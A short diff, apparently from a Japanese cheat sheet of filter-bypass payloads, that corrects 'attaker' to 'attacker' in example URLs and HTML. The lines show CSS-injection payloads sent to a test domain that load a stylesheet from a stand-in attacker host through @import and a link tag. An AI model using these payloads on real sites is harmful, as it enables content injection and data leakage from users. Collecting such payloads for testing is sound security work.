@@ -95,9 +95,9 @@ http://vulnerabledoma.in/bypass/text?q=%3Cstyle%3E@import%20%27//attacker/test.c
 ```html
 <style>@import '//attacker/test.css'</style>
 ```
-https://vulnerabledoma.in/bypass/text?q=%3Clink%20rel=stylesheet%20href=//attaker/test.css%3E
+https://vulnerabledoma.in/bypass/text?q=%3Clink%20rel=stylesheet%20href=//attacker/test.css%3E
 ```html
-<link rel=stylesheet href=//attaker/test.css>
+<link rel=stylesheet href=//attacker/test.css>
 ```
 ## バイパス
 
